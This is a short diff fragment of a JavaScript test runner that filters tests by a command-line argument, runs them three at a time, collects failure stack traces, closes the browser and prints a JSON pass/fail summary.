+const chosen = Object.entries(tests).filter(([name])=>name.includes(process.argv[2] ?? '')), failures = [];
+const count = chosen.length;
+// Three at a time. Each has a window of its own.
+await Promise.all([1,2,3].map(async()=>{for(let next;(next = chosen.shift());) try {await next[1]();} catch(error) {failures.push(`${next[0]}: ${error.stack}`);}}));
+await browser.close(); console.log(JSON.stringify({passed:count-failures.length,failures})); process.exit(failures.length ? 1 : 0);
